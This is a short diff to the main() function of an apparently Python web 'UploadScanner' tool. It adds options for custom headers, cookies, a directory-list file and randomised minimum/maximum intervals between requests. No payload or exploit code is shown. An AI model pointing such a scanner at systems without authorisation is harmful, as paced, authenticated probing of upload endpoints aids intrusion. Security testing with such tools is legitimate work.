+    parser.add_argument('--max-interval', type=float, default=2.0, help='请求最大间隔秒数 (默认: 2.0)')
     
     args = parser.parse_args()
+    
+    headers = {}
+    if args.header:
+        for h in args.header:
+            if ':' in h:
+                key, value = h.split(':', 1)
+                headers[key.strip()] = value.strip()
+    
+    cookies = None
+    if args.cookie:
+        cookies = args.cookie
+    
+    custom_dirs = args.custom_dirs if args.custom_dirs else None
     
     scanner = UploadScanner(
         target_url=args.url,
@@ -835,8 +894,13 @@ def main():
         proxy=args.proxy,
         timeout=args.timeout,
         verify_ssl=args.ssl_verify,
-        custom_dirs=args.custom_dirs,
-        verify_delay=args.verify_delay
+        custom_dirs=custom_dirs,
+        dirs_file=args.dirs_file,
+        verify_delay=args.verify_delay,
+        cookies=cookies,
+        headers=headers,
+        min_interval=args.min_interval,
+        max_interval=args.max_interval
     )
     
     scanner.scan()
